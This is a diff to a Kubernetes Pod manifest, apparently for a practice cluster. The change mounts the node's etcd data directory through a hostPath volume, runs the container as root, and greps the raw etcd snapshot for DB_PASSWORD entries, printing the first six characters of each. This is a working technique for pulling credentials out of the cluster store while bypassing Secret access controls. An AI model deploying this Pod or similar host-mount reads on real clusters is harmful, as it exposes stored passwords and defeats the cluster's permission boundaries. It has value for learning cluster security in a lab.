@@ -1,4 +1,5 @@
-# A Pod that looks into the disk of the server, not into a Secret object. Only for your own practice cluster.
+# A Pod that uses no Secret. It reads the store of the cluster on the disk of the server, and prints the first six signs of each value.
+# Only for your own practice cluster.
 apiVersion: v1
 kind: Pod
 metadata:
@@ -6,13 +7,18 @@ metadata:
   namespace: shop
 spec:
   restartPolicy: Never
+  volumes:
+    - name: disk
+      hostPath: {path: /var/lib/etcd}
   containers:
-    - name: look
+    - name: look-node
       image: greenleaf:1.5.0
       securityContext: {runAsUser: 0}
-      command: [sh, -c, "grep -ac shop-db /node/etcd/member/snap/db"]
       volumeMounts:
-        - {name: node, mountPath: /node, readOnly: true}
-  volumes:
-    - name: node
-      hostPath: {path: /var/lib}
+        - {name: disk, mountPath: /disk, readOnly: true}
+      command:
+        - sh
+        - -c
+        - >-
+          LC_ALL=C grep -aohE 'DB_PASSWORD..[0-9a-z-]{6}' /disk/member/snap/db
+          | LC_ALL=C sed 's/DB_PASSWORD../DB_PASSWORD: /' | sort -u
